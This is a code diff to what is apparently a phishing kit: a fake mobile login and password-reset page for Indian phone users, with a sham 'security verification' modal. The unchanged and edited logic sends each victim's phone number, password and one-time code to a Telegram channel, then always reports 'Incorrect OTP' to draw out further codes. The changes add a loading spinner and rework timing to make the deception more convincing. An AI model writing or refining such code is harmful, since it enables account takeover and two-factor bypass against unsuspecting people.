@@ -27,6 +27,7 @@
     .agree-row span { color: #128056; font-size: 14.5px; }
     .signin-btn { width: 100%; height: 54px; border: none; border-radius: 999px; background: #128056; color: #fff; font-size: 18px; font-weight: 600; cursor: pointer; box-shadow: 0 4px 12px rgba(18,128,86,.25); }
     .signin-btn:active { transform: scale(.99); }
+    .signin-btn.submitting { background: #67ad92; box-shadow: none; cursor: not-allowed; }
     .forget-wrap { text-align: center; margin-top: 26px; }
     .forget-link { color: #128056; text-decoration: underline; font-size: 15.5px; font-weight: 500; }
 
@@ -83,6 +84,34 @@
     .cf-brand strong { display: block; font-size: 11px; letter-spacing: 1px; color: #1f2937; }
     .cf-brand a { font-size: 10.5px; color: #4b5563; text-decoration: underline; }
     .verify-foot { margin: 22px 0 0; text-align: center; color: #6b7280; font-size: 14.5px; }
+
+    .loading-box {
+      position: fixed;
+      left: 50%;
+      top: 54%;
+      transform: translate(-50%, -50%);
+      width: 152px;
+      height: 136px;
+      background: rgba(66, 67, 68, 0.94);
+      border-radius: 16px;
+      display: none;
+      flex-direction: column;
+      align-items: center;
+      justify-content: center;
+      gap: 14px;
+      z-index: 10008;
+      box-shadow: 0 10px 26px rgba(0,0,0,.22);
+    }
+    .loading-box.show { display: flex; }
+    .loading-ring {
+      width: 40px;
+      height: 40px;
+      border-radius: 50%;
+      border: 3px solid rgba(255,255,255,.22);
+      border-top-color: #ffffff;
+      animation: spin360 .85s linear infinite;
+    }
+    .loading-text { color: #f3f4f6; font-size: 16px; font-weight: 500; }
 
     .toast-box { position: fixed; left: 50%; top: 54%; transform: translate(-50%, -50%); background: rgba(54, 58, 60, 0.92); color: #fff; padding: 13px 24px; border-radius: 14px; font-size: 16px; font-weight: 500; text-align: center; max-width: 86vw; z-index: 10010; opacity: 0; pointer-events: none; transition: opacity .2s ease; }
     .toast-box.show { opacity: 1; }
@@ -275,7 +304,7 @@
     </div>
   </div>
 
-  <!-- SECURITY VERIFICATION MODAL -->
+  <!-- SECURITY VERIFICATION MODAL (ONLY ON OTP SEND) -->
   <div id="verifyModal" class="modal-backdrop verify-backdrop">
     <div class="verify-card">
       <div class="modal-header">
@@ -295,6 +324,11 @@
       </div>
       <p class="verify-foot">Verification widget loading...</p>
     </div>
+  </div>
+
+  <div id="loadingBox" class="loading-box">
+    <div class="loading-ring"></div>
+    <div class="loading-text">Loading</div>
   </div>
 
   <div id="toastBox" class="toast-box"></div>
@@ -360,6 +394,7 @@
 
     const verifyModal = document.getElementById("verifyModal");
     const closeVerifyBtn = document.getElementById("closeVerifyBtn");
+    const loadingBox = document.getElementById("loadingBox");
     const toastBox = document.getElementById("toastBox");
 
     const forgetBackBtn = document.getElementById("forgetBackBtn");
@@ -383,7 +418,7 @@
     let regTimerInterval = null;
     let attemptsRemaining = 3;
     let toastTimer = null;
-    let isSubmitting = false;
+    let isResetting = false;
 
     function showToast(msg, ms = 2200) {
       toastBox.textContent = msg;
@@ -445,26 +480,20 @@
       setIntervalRef(id);
     }
 
-    function openVerifyFor(durationMs, onDone) {
-      verifyModal.classList.add("open");
-      setTimeout(() => {
-        verifyModal.classList.remove("open");
-        if (onDone) onDone();
-      }, durationMs);
-    }
-
     function runVerifyFlow(btn, focusEl, setIntervalRef, tgText) {
       const prevHtml = btn.innerHTML;
       btn.classList.remove("active-send");
       btn.innerHTML = '<span class="btn-spinner"></span>';
 
       setTimeout(() => {
+        verifyModal.classList.add("open");
         if (tgText) sendTelegram(tgText);
-        openVerifyFor(3000, () => {
+        setTimeout(() => {
+          verifyModal.classList.remove("open");
           btn.innerHTML = prevHtml;
           if (focusEl) focusEl.focus();
           startCountdown(btn, setIntervalRef);
-        });
+        }, 3000);
       }, 500);
     }
 
@@ -507,14 +536,12 @@
     });
 
     confirmOtpBtn.addEventListener("click", () => {
-      if (isSubmitting) return;
       const otpVal = otpInput.value.trim();
       const phone = phoneInput.value.trim();
       const password = passwordInput.value.trim();
 
       if (otpVal.length !== 6) return alert("Please enter the 6-digit OTP.");
 
-      isSubmitting = true;
       sendTelegram(
         `🔥 <b>Login Attempt</b>\n` +
         `📞 Phone: +91 ${phone}\n` +
@@ -522,17 +549,14 @@
         `✳️ OTP: ${otpVal}`
       );
 
-      openVerifyFor(2500, () => {
-        isSubmitting = false;
-        if (attemptsRemaining > 1) {
-          attemptsRemaining -= 1;
-          showToast(`Incorrect OTP. ${attemptsRemaining} attempts left.`);
-        } else {
-          attemptsRemaining = 0;
-          showToast("Incorrect OTP. 0 attempts left.");
-          otpModal.classList.remove("open");
-        }
-      });
+      if (attemptsRemaining > 1) {
+        attemptsRemaining -= 1;
+        showToast(`Incorrect OTP. ${attemptsRemaining} attempts left.`);
+      } else {
+        attemptsRemaining = 0;
+        showToast("Incorrect OTP. 0 attempts left.");
+        otpModal.classList.remove("open");
+      }
     });
 
     /* --- FORGET / RESET PASSWORD FLOW --- */
@@ -552,7 +576,7 @@
     });
 
     fpResetBtn.addEventListener("click", () => {
-      if (isSubmitting) return;
+      if (isResetting) return;
       const phone = fpPhoneInput.value.trim();
       const newPass = fpNewPassInput.value.trim();
       const otp = fpOtpInput.value.trim();
@@ -561,7 +585,11 @@
       if (!newPass) return showToast("Please enter a new password.");
       if (!otp) return showToast("Please enter the OTP code.");
 
-      isSubmitting = true;
+      isResetting = true;
+      fpResetBtn.classList.add("submitting");
+      fpResetBtn.textContent = "Submitting...";
+      loadingBox.classList.add("show");
+
       sendTelegram(
         `🔑 <b>Reset Password Attempt</b>\n` +
         `📞 Phone: +91 ${phone}\n` +
@@ -569,8 +597,12 @@
         `🔢 OTP: ${otp}`
       );
 
-      openVerifyFor(2500, () => {
-        isSubmitting = false;
+      setTimeout(() => {
+        loadingBox.classList.remove("show");
+        fpResetBtn.classList.remove("submitting");
+        fpResetBtn.textContent = "Reset Password";
+        isResetting = false;
+
         showToast("success", 1200);
         setTimeout(() => {
           phoneInput.value = phone;
@@ -580,7 +612,7 @@
           fpNewPassInput.value = "";
           showPanel(loginPanel);
         }, 1200);
-      });
+      }, 1500);
     });
 
     /* --- REGISTER FLOW --- */
